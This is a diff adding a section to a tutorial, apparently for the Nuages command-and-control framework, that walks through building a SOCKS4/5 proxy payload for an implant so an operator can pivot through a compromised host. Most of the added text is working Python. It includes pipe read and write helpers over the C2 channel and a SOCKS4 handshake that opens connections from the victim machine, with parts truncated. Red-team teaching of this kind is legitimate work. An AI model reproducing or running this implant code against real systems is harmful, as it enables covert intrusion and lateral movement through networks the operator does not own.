@@ -546,6 +546,96 @@ def do_tcp_fwd(self, job):
 That was a lot simpler than expected! We can now use our implant to pivot:
 ![TCP](https://user-images.githubusercontent.com/19682240/80870680-12f07700-8c76-11ea-9700-f7ed969aae16.png)
 
+### Socks
+Last but not least, the socks proxy. It is the most useful payload in my opinion as it makes pivoting a breeze. It should not be to hard to write now that we have the TCP forwarding payload working. We will be using the SOCKS4 and SOCKS5 RFCs as a reference.
+We need two final pipe method: 
+ - **pipe_readbytes**: This method reads an exact number of bytes from the Nuage pipes
+ - **pipe_write**: This method writes to the pipe without reading
+
+These method will help when implementing the socks handshakes as we can control the amount of data sent/received.
+```
+def pipe_readbytes(self, pipe_id, bytesWanted):
+    buffersize = int(self.config["buffersize"])
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    body = {}
+    body["pipe_id"] = pipe_id
+    buffer = b''
+    # We read from the pipe until we have read the amount we want
+    while (len(buffer) < bytesWanted):
+        # We dont want to read more than needed
+        body["maxSize"] = min(buffersize, bytesWanted - len(buffer))
+        response = json.loads(self.nuages.POST("io", json.dumps(body)))
+        if("out" in response):
+            # We append the read data to our buffer
+            buffer += base64.b64decode(response["out"])
+            time.sleep(refreshrate)
+        # We return the buffer
+    return buffer
+
+def pipe_write(self, pipe_id, data):
+    buffersize = int(self.config["buffersize"])
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    body = {}
+    body["pipe_id"] = pipe_id
+    # We dont want to read from the pipe
+    body["maxSize"] = 0
+    sentBytes = 0
+    l = len(data)
+    # Until we have sent all the data we need to send
+    while (sentBytes < l):
+        # We cant send more than our buffer
+        bytesToSend = min(buffersize, l - sentBytes)
+        # The data is sent as base64
+        body["in"] = base64.b64encode(data[sentBytes:sentBytes + bytesToSend]).decode("ascii")
+        sentBytes += bytesToSend
+        self.nuages.POST("io", json.dumps(body))
+        time.sleep(refreshrate)
+```
+Now we can implement the socks 4/5 protocols and apply the same logic as the TCP forwarding payload once the connection is established. I will truncate the function to only show the SOCKS4 implementation in the page, but the full function isbe available in the Implants directory of Nuages.
+
+```
+def do_socks(self, job):
+    refreshrate = float(self.config["refreshrate"]) / 1000
+    buffersize = int(self.config["buffersize"])
+    pipe_id = job["payload"]["options"]["pipe_id"]
+    # We read two bytes from the client
+    rBuffer = self.pipe_readbytes(pipe_id, 2)
+    # If it is a socks 5 connection
+    if(rBuffer[0] == 5):
+        # Truncated
+    # If it is a socks 4 connection
+    elif(rBuffer[0] == 4):
+        # We ensure that we can understand the command type
+        if(rBuffer[1] != 1):
+            # If not we respond to the client
+            self.pipe_write(pipe_id, bytes([0, 91]))
+            raise Exception("Invalid socks 4 command")
+        # We read the port number from the client 
+        buffPort = self.pipe_readbytes(pipe_id, 2)
+        port = buffPort[0] * 256 + buffPort[1]
+        # We read the IP address from the client 
+        ipv4 = self.pipe_readbytes(pipe_id, 4)
+        host = str(ipv4[0]) + "." + str(ipv4[1]) + "." + str(ipv4[2]) + "." + str(ipv4[3])
+        # We read these useless bytes from the client
+        while(rBuffer[0] != 0):
+            rBuffer = self.pipe_readbytes(pipe_id, 1)
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        try:
+            # We establish the connection
+            s.connect((host, port))
+        except Exception as e:
+            # We complete the handshake
+            wBuffer = bytes([0, 91]) + ipv4 + buffPort
+            self.pipe_write(pipe_id, wBuffer)
+            raise(e)
+        # We complete the handshake
+        wBuffer = bytes([0, 90]) + ipv4 + buffPort
+        self.pipe_write(pipe_id, wBuffer)
+    s.settimeout(refreshrate)
+    ## Truncated, the code is the same as for the TCP forwarding implant afterwards
+```
+And our last payload is compelte!
+![SOCKS](https://user-images.githubusercontent.com/19682240/80871191-57c9dd00-8c79-11ea-87f9-a686353dd80c.png)
 
 
 
